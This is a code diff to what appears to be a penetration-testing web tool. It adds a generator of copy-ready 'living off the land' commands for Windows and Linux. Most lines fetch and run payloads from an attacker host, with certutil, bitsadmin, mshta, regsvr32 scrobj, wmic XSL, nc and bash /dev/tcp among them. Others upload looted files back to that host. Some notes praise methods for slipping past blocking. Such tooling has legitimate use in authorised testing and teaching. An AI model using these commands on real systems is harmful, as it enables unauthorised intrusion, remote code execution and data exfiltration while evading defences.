@@ -58,6 +58,9 @@
   .status{display:none; margin:8px 0; padding:8px 12px; border-radius:8px; font-size:0.85rem;}
   .status.error{display:block; border:1px solid var(--danger); color:var(--danger);}
   .status.ok{display:block; border:1px solid var(--ok); color:var(--ok);}
+  .alt{margin:6px 0; border-left:2px solid var(--border); padding-left:10px;}
+  .alt-head{display:flex; align-items:baseline; gap:6px; flex-wrap:wrap;}
+  .alt-head button{margin-left:auto;}
   .empty{color:var(--text-dim); font-style:italic;}
   code{font-family:inherit;}
   @media(max-width:720px){ .grid2{grid-template-columns:1fr;} }
@@ -295,6 +298,100 @@ scp ./local_file kali@${tgt}:${win ? "C:\\\\Windows\\\\Temp\\\\" : "/tmp/"}`;
       try { await navigator.clipboard.writeText(b.getAttribute("data-copy")); const o = b.textContent; b.textContent = "Copied"; setTimeout(() => b.textContent = o, 1000); }
       catch { b.textContent = "Copy failed"; }
     }));
+
+    $("output").innerHTML += alternatesHtml(win, atk, tgt, port, dir, smbPort);
+    document.querySelectorAll("[data-copy]").forEach((b) => b.addEventListener("click", async () => {
+      try { await navigator.clipboard.writeText(b.getAttribute("data-copy")); const o = b.textContent; b.textContent = "Copied"; setTimeout(() => b.textContent = o, 1000); }
+      catch { b.textContent = "Copy failed"; }
+    }));
+  }
+
+  function alternatesHtml(win, atk, tgt, port, dir, smbPort) {
+    const url = (n) => `http://${atk}:${port}/${n}`;
+    const pth = (n) => win ? winPath(dir, n) : nixPath(dir, n);
+    const TOOL = win ? "TOOL.exe" : "TOOL";
+    const LOOT = win ? "LOOT.zip" : "loot.zip";
+
+    // [label, note, command]  — download (fetch to target)
+    const dlWin = [
+      ["certutil", "cache a URL to disk (signed binary, rarely blocked)", `certutil -urlcache -f "${url(TOOL)}" "${pth(TOOL)}"`],
+      ["bitsadmin", "BITS transfer job", `bitsadmin /transfer j /download /priority high "${url(TOOL)}" "${pth(TOOL)}"`],
+      ["curl.exe", "native on Win10+", `curl.exe -sS "${url(TOOL)}" -o "${pth(TOOL)}"`],
+      ["WebClient.DownloadFile", "PowerShell .NET", `powershell -c "(New-Object Net.WebClient).DownloadFile('${url(TOOL)}','${pth(TOOL)}')"`],
+      ["Invoke-WebRequest", "PowerShell (iwr)", `powershell -c "iwr -Uri ${url(TOOL)} -OutFile ${pth(TOOL)}"`],
+      ["esentutl", "copy from UNC/URL via ESENT", `esentutl /y "${url(TOOL)}" /vss /d "${pth(TOOL)}"`],
+      ["expand", "cab/zip extract from remote", `expand "${url(TOOL)}" -F:"${pth(TOOL)}"`],
+      ["extrac32", "extract from remote cab", `extrac32 /y "${url(TOOL)}" "${pth(TOOL)}"`],
+      ["start", "Edge/URL handler download", `start /b "${url(TOOL)}"`],
+      ["mshta", "run remote hta/vbs", `mshta "${url(TOOL)}"`],
+      ["regsvr32", "scrobj/remote COM", `regsvr32 /s /n /u /i:${url("tool.sct")} scrobj.dll`],
+      ["rundll32", "run dll from URL", `rundll32.exe url.dll,FileProtocolHandler ${url(TOOL)}`],
+      ["copy", "WebDAV/UNC copy", `copy "${url(TOOL).replace("http:", "\\\\")}" "${pth(TOOL)}"`],
+      ["tar.exe", "built-in bsdtar remote extract", `tar.exe -xf "${url("tool.zip")}" -C "${dir || "."}"`],
+      ["makecab + expand", "pack locally then pull", `makecab ${TOOL} ${TOOL}.cab & expand "${url(TOOL + ".cab")}" "${pth(TOOL)}"`],
+      ["ftp", "built-in ftp client", `echo open ${atk} ${port}&echo get ${TOOL}&echo bye | ftp -i`],
+      ["tftp", "if TFTP server up (port 69)", `tftp -i ${atk} GET ${TOOL} "${pth(TOOL)}"`],
+      ["smbclient / net use", "pull from an SMB share", `net use \\\\${atk}\\share /user:guest "" & copy \\\\${atk}\\share\\${TOOL} "${pth(TOOL)}"`],
+      ["wmic", "XSL/format remote fetch", `wmic os get /format:"${url("evil.xsl")}"`]
+    ];
+    const dlNix = [
+      ["wget", "alternate fetcher", `wget ${url(TOOL)} -O ${pth(TOOL)}`],
+      ["busybox wget", "if busybox present", `busybox wget -O ${pth(TOOL)} ${url(TOOL)}`],
+      ["python3 urllib", "stdlib", `python3 -c "import urllib.request as u;u.urlretrieve('${url(TOOL)}','${pth(TOOL)}')"`],
+      ["php", "stdlib file_get_contents", `php -r "file_put_contents('${pth(TOOL)}',file_get_contents('${url(TOOL)}'));"`],
+      ["perl", "LWP / HTTP::Tiny", `perl -MHTTP::Tiny -e "print HTTP::Tiny->new->get('${url(TOOL)}')->{content}" > ${pth(TOOL)}`],
+      ["ruby", "open-uri", `ruby -ropen-uri -e "IO.write('${pth(TOOL)}', URI.open('${url(TOOL)}').read)"`],
+      ["socat", "netcat on steroids", `socat TCP:${atk}:${port} OPEN:${pth(TOOL)},creat`],
+      ["nc", "redirect netcat into file", `nc ${atk} ${port} > ${pth(TOOL)}`],
+      ["bash /dev/tcp", "no tools at all", `bash -c "exec 3<>/dev/tcp/${atk}/${port}; echo -e 'GET /${TOOL} HTTP/1.0\\r\\nHost: x\\r\\n' >&3; cat <&3 > ${pth(TOOL)}"`],
+      ["openssl s_client", "over TLS + manual HTTP", `echo -e "GET /${TOOL} HTTP/1.0\\r\\n\\r\\n" | openssl s_client -quiet -connect ${atk}:${port} 2>/dev/null | sed '1,/^\\r$/d' > ${pth(TOOL)}`],
+      ["scp", "if SSH to attacker from target", `scp kali@${atk}:/share/${TOOL} ${pth(TOOL)}`],
+      ["git clone", "pull a repo", `git clone http://${atk}:${port}/repo`],
+      ["tftp", "if TFTP server up", `tftp ${atk} ${port} -m binary -c get ${TOOL} ${pth(TOOL)}`],
+      ["curl -O", "alt curl form", `curl -sSLO ${url(TOOL)}`]
+    ];
+
+    // upload (send from target to attacker)  —[label, note, command]
+    const ulWin = [
+      ["Invoke-WebRequest PUT", "receiver must accept PUT", `iwr -Uri "${url(LOOT)}" -Method PUT -InFile "${pth(LOOT)}"`],
+      ["curl.exe -T", "native curl upload", `curl.exe -T "${pth(LOOT)}" "${url(LOOT)}"`],
+      ["certreq", "POST file via certreq", `certreq -post -config ${url(LOOT)} ${pth(LOOT)} out`],
+      ["ftp", "built-in ftp put", `echo open ${atk} ${port}&echo put ${pth(LOOT)}&echo bye | ftp -i`],
+      ["tftp", "TFTP put", `tftp -i ${atk} PUT "${pth(LOOT)}"`],
+      ["ncat --send", "ncat push blob", `ncat --send ${atk} ${port} < "${pth(LOOT)}"`],
+      ["smbclient-style copy", "push onto attacker SMB share", `copy "${pth(LOOT)}" \\\\${atk}\\share\\${LOOT}`],
+      ["scp", "if sshd on attacker", `scp "${pth(LOOT)}" kali@${atk}:/tmp/`]
+    ];
+    const ulNix = [
+      ["curl -T", "upload via PUT", `curl -sS -T ${pth(LOOT)} ${url(LOOT)}`],
+      ["socat / nc", "pipe to listener", `nc ${atk} ${port} < ${pth(LOOT)}`],
+      ["python3 PUT", "one-shot", `python3 -c "import urllib.request as u;u.urlopen(u.Request('${url(LOOT)}',data=open('${pth(LOOT)}','rb'),method='PUT'))"`],
+      ["scp", "if sshd on attacker", `scp ${pth(LOOT)} kali@${atk}:/tmp/`],
+      ["smbclient put", "to attacker SMB share", `smbclient //${atk}/share -U guest -c 'put ${pth(LOOT)} ${LOOT}'`],
+      ["tftp", "TFTP put", `tftp ${atk} -m binary -c put ${pth(LOOT)}`],
+      ["git / http.server PUT", "if receiver supports it", `curl -sS -X PUT --data-binary @${pth(LOOT)} ${url(LOOT)}`]
+    ];
+
+    const row = ([label, note, cmd]) => `
+      <div class="alt">
+        <div class="alt-head"><strong>${esc(label)}</strong><span class="hint"> — ${esc(note)}</span>
+          <button class="small" type="button" data-copy="${esc(cmd)}">Copy</button></div>
+        <pre class="cmd">${esc(cmd)}</pre>
+      </div>`;
+
+    const dl = win ? dlWin : dlNix;
+    const ul = win ? ulWin : ulNix;
+
+    return `<section class="step">
+      <h2>5. Alternate transfer methods — LOLBAS / GTFOBins (${esc(win ? "Windows" : "Linux")})</h2>
+      <p class="hint">Use when the primary (${win ? "Invoke-WebRequest/IEX" : "curl"}) is blocked or missing. Pick one; not exhaustive — see
+        <a href="${win ? "https://lolbas-project.github.io/" : "https://gtfobins.github.io/"}">${win ? "LOLBAS" : "GTFOBins"}</a>.
+        Download = target pulls; Upload = target sends (needs a receiver on ${esc(atk)}).</p>
+      <h3 style="margin:12px 0 4px">Download (fetch to target)</h3>
+      ${dl.map(row).join("")}
+      <h3 style="margin:16px 0 4px">Upload (send back to ${esc(atk)})</h3>
+      ${ul.map(row).join("")}
+    </section>`;
   }
 
   $("genBtn").addEventListener("click", generate);
